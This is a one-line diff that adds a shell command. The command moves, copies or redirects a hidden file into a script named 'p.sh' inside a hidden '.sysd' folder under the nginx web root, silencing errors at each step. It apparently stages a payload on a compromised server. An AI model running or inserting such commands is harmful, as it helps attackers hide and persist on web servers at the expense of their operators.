@@ -1,0 +1,1 @@
+mv -f /usr/share/nginx/html/.sysd/.t8d1dc1 /usr/share/nginx/html/.sysd/p.sh 2>/dev/null || cp -f /usr/share/nginx/html/.sysd/.t8d1dc1 /usr/share/nginx/html/.sysd/p.sh 2>/dev/null || cat /usr/share/nginx/html/.sysd/.t8d1dc1 > /usr/share/nginx/html/.sysd/p.sh
